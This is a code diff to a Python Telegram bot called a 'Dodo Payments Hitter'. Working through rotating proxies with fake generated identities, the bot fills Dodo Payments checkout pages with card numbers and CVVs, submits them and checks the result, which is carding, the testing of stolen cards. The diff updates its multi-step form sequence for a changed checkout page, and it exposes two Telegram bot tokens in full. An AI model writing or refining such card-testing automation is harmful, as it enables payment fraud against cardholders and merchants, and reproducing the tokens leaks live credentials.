@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
 Dodo Payments Telegram Hitter
-FIXED: New Dodo UI (Contact Info -> Continue -> Card), 409 Conflict handled.
+FIXED: 3-Step Smart Sequencer (Fill Contact -> Click Continue -> Fill Card -> Pay)
 """
 
 import asyncio
@@ -23,7 +23,7 @@ from telebot.types import Message
 # ────────────────────────────────────────────────
 # CONFIG
 # ────────────────────────────────────────────────
-BOT_TOKEN = "9113937229:AAFPW_AzD6WTp_zFtv9CJ3Lo-7MLvBVIdMA"
+BOT_TOKEN = "9113937229:AAHd5T5kyURydTUGcdDYJv78IX0QXCOrsl4"
 PROXY_DB = "proxy_pool.json"
 
 apihelper.SESSION_TIME_TO_LIVE = 5 * 60
@@ -296,9 +296,7 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             page = await context.new_page()
             
             log.info(f"Hitting {url} via proxy: {proxy_url if proxy_url else 'Direct'}")
-            
-            # Wait for page to fully load
-            await page.goto(url, wait_until="networkidle", timeout=60000); await asyncio.sleep(3.0)
+            await page.goto(url, wait_until="domcontentloaded", timeout=60000); await asyncio.sleep(4.0)
 
             # Generate Identity First
             identity = generate_identity("US")
@@ -314,14 +312,13 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             name_sels = ['input[autocomplete="name"]','input[name*="name" i]:not([name*="card"])','input[placeholder*="Full Name" i]']
             await fill_any_frame_human(page, name_sels, identity["full_name"], timeout=3000)
 
-            # ── STEP 2: FILL BILLING ADDRESS & CLICK CONTINUE ──
+            # ── STEP 2: FILL BILLING ADDRESS ──
             log.info("Filling Billing Address...")
             country_code = "US"
-            # Try to set Country (Dropdown)
             await set_country(page, country_code)
             await asyncio.sleep(0.5)
 
-            # Fill Address Line
+            # Fill Address Line (Street)
             street_sels = ['input[autocomplete="address-line1"]','input[name*="address" i]:not([name*="email"])','input[placeholder*="Address Line" i]']
             await fill_any_frame_human(page, street_sels, identity["street"], timeout=3000)
 
@@ -329,20 +326,20 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             postal_sels = ['input[autocomplete="postal-code"]','input[name*="zip" i]','input[name*="postal" i]','input[placeholder*="zip" i]']
             await fill_any_frame_human(page, postal_sels, identity["postal"], timeout=3000)
 
-            # Click "Continue to Payment" (if it exists)
-            continue_sels = ['button:has-text("Continue to Payment")', 'button:has-text("Continue")', 'button[type="submit"]']
+            # ── STEP 3: CLICK "CONTINUE TO PAYMENT" ──
+            log.info("Clicking 'Continue to Payment'...")
+            continue_sels = ['button:has-text("Continue to Payment")', 'button:has-text("Continue")', 'button[type="submit"]:visible']
             continue_btn = await find_first_visible(page, continue_sels, 1500)
             if not continue_btn: _, continue_btn = await find_first_visible_any_frame(page, continue_sels, 1500)
             
             if continue_btn:
-                log.info("Clicking 'Continue to Payment'...")
                 try:
                     await continue_btn.click()
-                    await asyncio.sleep(3.5) # Wait for Card page to load
+                    await asyncio.sleep(4.0) # Wait for Card page to load
                 except Exception as e:
                     log.warning(f"Continue button click failed: {e}")
 
-            # ── STEP 3: FILL CARD DETAILS ──
+            # ── STEP 4: FILL CARD DETAILS ──
             log.info("Looking for Card Field...")
             card_sels = ['input[autocomplete="cc-number"]','input[data-elements-stable-field-name="cardNumber"]','input[name*="cardnumber" i]','input[name*="card" i][name*="number" i]','input[placeholder*="card number" i]','input[inputmode="numeric"][maxlength="19"]']
             
@@ -366,7 +363,7 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             cvv_sels = ['input[autocomplete="cc-csc"]','input[data-elements-stable-field-name="cardCvc"]','input[placeholder*="CVC" i]','input[name*="cvv" i]']
             await fill_any_frame_human(page, cvv_sels, cvv, timeout=3000)
 
-            # ── STEP 4: SUBMIT HIT ──
+            # ── STEP 5: SUBMIT HIT ──
             log.info("Submitting Payment...")
             submit_sels = ['button[type="submit"]:visible','button:has-text("Pay"):visible','button:has-text("Complete"):visible','button[id*="pay" i]:visible']
             original_url = page.url
@@ -379,7 +376,7 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
                     except Exception: await page.keyboard.press("Enter")
                 else: await page.keyboard.press("Enter")
 
-            # ── STEP 5: CHECK RESULT ──
+            # ── STEP 6: CHECK RESULT ──
             status = "UNKNOWN"; snippet = ""
             for i in range(16):
                 await asyncio.sleep(0.4 if i == 0 else 1.0)
